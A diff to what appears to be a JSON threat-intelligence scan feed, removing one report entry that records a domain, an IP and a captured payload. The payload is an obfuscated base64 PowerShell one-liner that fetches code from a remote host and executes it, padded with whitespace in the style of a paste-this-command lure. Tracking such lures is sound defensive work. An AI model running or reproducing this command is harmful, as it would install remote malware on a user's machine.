@@ -2155,18 +2155,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxo7gvm015tn0omlktoa0zzj",
     "ScannedAt": "2026-12-15T04:32:40.020000+00:00"
-  },
-  {
-    "UrlDomain": "orbis-asset.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "160.153.0.45"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxo6me6p15si0oml1g7ho1dx",
-    "ScannedAt": "2026-12-15T04:08:57.724000+00:00"
   }
 ]
